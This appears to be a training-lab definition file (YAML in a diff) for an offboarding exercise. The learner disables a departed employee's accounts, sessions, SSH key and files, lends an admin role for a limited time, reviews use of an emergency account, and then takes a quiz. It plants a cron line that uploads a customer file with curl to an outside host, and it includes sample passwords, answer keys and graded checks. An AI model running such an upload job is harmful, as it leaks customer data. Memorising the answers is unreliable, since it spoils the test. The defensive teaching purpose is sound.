@@ -1,0 +1,65 @@
+schema_version: 1
+id: 14-joiners-and-leavers
+title: The man who left in October
+summary: Dylan left the company three weeks ago. Yesterday evening he read the customer list. Compare the staff list with the accounts, close every way that Dylan still has, welcome a new colleague, take back an old role, and lend a big one for an hour only.
+track: core
+difficulty: intermediate
+estimated_minutes: 55
+tags: [joiner mover leaver, offboarding, privileged access, just in time, break glass, service accounts, access review]
+objectives: [Compare a staff list with the accounts and find what does not fit, "Close all ways of a leaver: sign-in, sessions, system account, keys, jobs and files", Take roles back when somebody moves, Lend an administrator role for a short time and watch the emergency account]
+standards: {nist: [SP 800-53 AC-2, SP 800-53 AC-6, CSF PR.AA-05], cwe: [CWE-286, CWE-269], cis: ["CIS 5.3", "CIS 6.2"], mitre_attack: [T1078, T1098.004, T1053.003]}
+lesson: lesson.md
+desktop:
+  machine: linux
+  world: {admin: true, host: id01, ip: 10.20.4.70}
+  kits: [web, cookies, identity]
+  apps: [terminal, tide, editor, files, guide]
+  open: [terminal]
+  banner: false
+  notify: {title: "From Paige: customers get strange calls", body: "Two customers say that a man offers them our prices, only a little lower. He knows everything about them. Lily in the staff office has put the staff list into your folder hr. Please compare it with our accounts. The list of accounts comes from sudo hidctl names on. The sudo password is shellschool.", icon: terminal}
+  users:
+    dylan: {uid: 1031, gecos: "Dylan Fox", password: Anchor-Chain-12, groups: [yard]}
+  groups: {yard: 1040}
+  files:
+    - {path: /home/learner/hr/people.csv, content: "login,name,job,first_day,last_day\nmary,Mary Oakley,office,2019-03-01,\npaige,Paige Riley,IT,2017-08-14,\nmartin,Martin Olson,yard,2015-01-05,\nlily,Lily Bright,staff office,2021-06-01,\njason,Jason Cole,finance since 2026-10-01 (before: IT),2020-02-03,\ntyler,Tyler Marsh,yard,2020-09-01,\nowen,Owen Price,yard,2018-04-16,2026-12-31\ndylan,Dylan Fox,IT,2022-05-02,2026-10-30\nruth,Ruth Kane,office,2016-11-01,2026-11-13\nholly,Holly Dean,yard,2026-11-18,\n"}
+    - {path: /home/learner/hr/machines.csv, content: "login,owner,purpose\nbreakglass,Paige Riley,emergency only. Password in the safe\nlabelprint,Dylan Fox,printed the labels of the old hall. The printer was sold in 2025\n"}
+    - {path: /home/dylan/.ssh/authorized_keys, owner: dylan, mode: "600", content: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEk5c0VvT2pQd1h4Z2JrU3ZtTnFyQWZLZ1pUd0hY dylan@home\n", age: 400}
+    - {path: /var/spool/cron/crontabs/dylan, owner: dylan, mode: "600", content: "# every night: a copy for me\n30 2 * * * curl -s -T /srv/yard/customers.csv https://files.example/dylan/\n", age: 21}
+    - {path: /srv/yard/berth-plan.csv, owner: dylan, group: yard, mode: "640", content: "berth,ship,from\n4,Aurora,2026-11-19\n7,Nordlys,2026-11-21\n", age: 25}
+    - {path: /srv/yard/customers.csv, owner: paige, group: yard, mode: "640", content: "customer,price\nKelp and Sons,412\nTidewatch,388\n", age: 9}
+    - {path: /srv/yard/crane/limits.txt, owner: dylan, group: yard, mode: "640", content: "crane 2: 40 t\ncrane 3: 25 t in strong wind\n", age: 90}
+  web:
+    sites:
+      - use: idp
+        oldLog: leavers
+        users: {jason: {role: admin, last: 2026-11-17 19:02}}
+        extra:
+          dylan: {pass: Anchor-Chain-12, name: Dylan Fox, role: staff, dept: IT, email: dylan@harbourline.lab, phone: "+44 7700 900191", sub: 5e0c77d1}
+          ruth: {pass: Old-Lantern-88, name: Ruth Kane, role: staff, dept: office, email: ruth@harbourline.lab, phone: "+44 7700 900192", sub: 0a94be21}
+          breakglass: {pass: Safe-On-Floor-2, name: Emergency account, role: admin, dept: IT, email: it@harbourline.lab, sub: 77d0ab35}
+          labelprint: {pass: labels, name: Label printer, role: staff, dept: yard, email: it@harbourline.lab, sub: c1187f60, last: 2025-03-02 08:11}
+        sessions: [{user: dylan, ago: 622, ip: 203.0.113.50}]
+    links: [["Harbour ID", "https://id.harbourline.lab/"]]
+    start: https://id.harbourline.lab/
+checks:
+  - {id: who, title: "Compare the staff list with `sudo hidctl names on`. Two people have left, and still have an account that is on. Who?", detail: "Look at the column `last_day`. Today is 18 November 2026.", type: answer_submitted, prompt: Two names, accept: ["dylan and ruth", "/dylan[\\s\\S]*ruth/", "/ruth[\\s\\S]*dylan/"], verify: "comm -12 <(awk -F, 'NR>1 && $5!=\"\" && $5<\"2026-11-18\" {print $1}' hr/people.csv | sort) <(sudo hidctl names on) | paste -sd' '"}
+  - {id: used, title: "Did one of them use the account after the last day? Look for `dylan` in the log. What did he open on 17 November?", detail: "`/var/log/harbour-id/auth.log`", type: answer_submitted, prompt: What did he open?, accept: [customer list, "/customer/"], verify: "grep 'opened user=dylan' /var/log/harbour-id/auth.log | grep -o 'customer-list'"}
+  - {id: off, title: "Switch off both accounts in Harbour ID. The open session of Dylan must end, too", type: simulated_state, condition: "user(dylan, off == true) && user(ruth, off == true) && nosession(dylan) && !user(owen, off == true)"}
+  - {id: linux, title: "Dylan also has an account on this Linux server. Lock its password **and** let the account expire", type: simulated_state, condition: "locked(dylan) && has(/etc/shadow, /^dylan:(?:[^:]*:){6}(\\d\\d?\\d?\\d?|1\\d\\d\\d\\d|20[0-6]\\d\\d|207[0-6]\\d|2077[0-5]):/m)"}
+  - {id: key, title: "A key needs no password. Remove the SSH key of Dylan from this server", detail: "It is in his home folder, in `.ssh/authorized_keys`", type: simulated_state, condition: "gone(/home/dylan/.ssh/authorized_keys) || !has(/home/dylan/.ssh/authorized_keys, /ssh-/)"}
+  - {id: cron, title: "Something of Dylan still works every night at 02:30. Read it. Which file does it send away?", type: answer_submitted, prompt: Name of the file, accept: [customers.csv, "/customers/"], verify: "sudo crontab -l -u dylan | grep -o 'customers.csv'"}
+  - {id: stop, title: "Stop this job for ever", type: simulated_state, condition: "gone(/var/spool/cron/crontabs/dylan) || !has(/var/spool/cron/crontabs/dylan, /customers/)"}
+  - {id: files, title: "Find all files under `/srv` that belong to Dylan, and give them to `martin`. The yard still needs them", type: simulated_state, condition: "owner(/srv/yard/berth-plan.csv, martin) && owner(/srv/yard/crane/limits.txt, martin) && owner(/srv/yard/customers.csv, paige)"}
+  - {id: join, title: "Holly Dean starts today. She is in the staff list, but has no account. Give her one in Harbour ID, with the name `holly`", type: simulated_state, condition: "user(holly, role == staff) && user(holly, name == Holly Dean)"}
+  - {id: glass, title: "Yesterday at 19:06 somebody used the emergency account `breakglass`, and there was no emergency. Whose computer was it?", detail: "Compare the address with the other lines of the log", type: answer_submitted, prompt: Name, accept: [jason, "/jason/"], verify: "grep \"event=login .*ip=$(grep 'login user=breakglass' /var/log/harbour-id/auth.log | grep -o 'ip=[0-9.]*' | cut -d= -f2)\" /var/log/harbour-id/auth.log | grep -v breakglass | tail -1 | grep -o 'user=[a-z]*' | cut -d= -f2"}
+  - {id: mover, title: "Jason moved to finance on 1 October. Take the role `admin` back, and cancel the password of `breakglass`, because he knows it", type: simulated_state, condition: "user(jason, role == staff) && user(breakglass, must == true)"}
+  - {id: lend, title: "Martin must change a certificate this morning. Do not make him an administrator. **Lend** him the role for at most 60 minutes, and write why", type: simulated_state, condition: "logLike(/event=role-lent user=martin by=hidctl role=admin minutes=([5-9]|[1-5]\\d|60) /)"}
+  - {id: ends, title: "Move the clock two hours on, and check that Martin is `staff` again. Nobody had to remember it", type: simulated_state, after: lend, condition: "user(martin, role == staff) && sinceLogLike(lend, /event=role-returned user=martin/)"}
+  - {id: again, title: "One account belongs to no person and to no machine that still exists. Switch it off. Then compare the two lists again: only `breakglass` may be left", detail: "`hr/machines.csv` tells what the accounts without a person are for", type: simulated_state, after: off, condition: "user(labelprint, off == true) && user(dylan, off == true) && user(ruth, off == true) && !user(breakglass, off == true) && printed(/^breakglass\\s*$/)"}
+flags: []
+quiz:
+  - {id: q1, prompt: "Somebody changes from IT to finance. What is forgotten most often?", options: ["To give the person a new desk", "To take the old rights away", "To make a new email address for the person", "To tell the person about the new password rules"], correct: 1, explanation: "New rights are asked for loudly. Old rights hurt nobody, so nobody reports them. After ten years such a person can do everything."}
+  - {id: q2, prompt: "You locked the password of a Linux account with `passwd -l`. How can the person still come in?", options: ["With the old password, for one more day", "With sudo, from the outside", "With an SSH key that is on the server", "Not at all, the account is dead now"], correct: 2, explanation: "SSH with a key never asks for the password. Let the account expire as well, and remove the key."}
+  - {id: q3, prompt: "Why do you switch an account off, and not delete it at once?", options: ["Log lines and files still point to it", "Deleting an account needs a licence", "The person may want to read the mails later", "A deleted account can still sign in for a month"], correct: 0, explanation: "You may still have to find out what the account did. Delete it later, after a fixed time."}
+  - {id: q4, prompt: "What is the best use of an emergency account?", options: ["Daily work, because it always works", "Work at night, when no colleague can help", "A shared account for the whole IT team", "Almost never, and every use rings a bell"], correct: 3, explanation: "It opens everything and often has no second person behind it. So it lies in a safe, and every sign-in is an alarm that somebody must explain."}
+  - {id: q5, prompt: "What is the gain when a role is lent for one hour?", options: ["The work is done faster within one hour", "The log needs less space on the disk", "A thief of the account finds no big rights on most days", "The person does not need a second proof any more for this hour"], correct: 2, explanation: "Rights that are not there cannot be stolen. This is called just-in-time access."}
